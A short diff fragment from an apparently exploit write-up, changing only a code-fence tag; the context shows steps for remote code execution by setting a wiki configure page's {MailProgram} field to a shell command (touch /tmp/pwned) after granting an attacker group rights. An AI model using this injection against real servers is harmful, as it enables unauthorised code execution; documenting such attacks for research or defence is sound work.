@@ -92,7 +92,7 @@ text=   * Set GROUP = AttackerUsername
 
 ### Step 3: RCE via Mail Program Config
 
-```
+```text
 # https://target.example.com/bin/configure
 # Set {MailProgram}:
 /usr/bin/touch /tmp/pwned
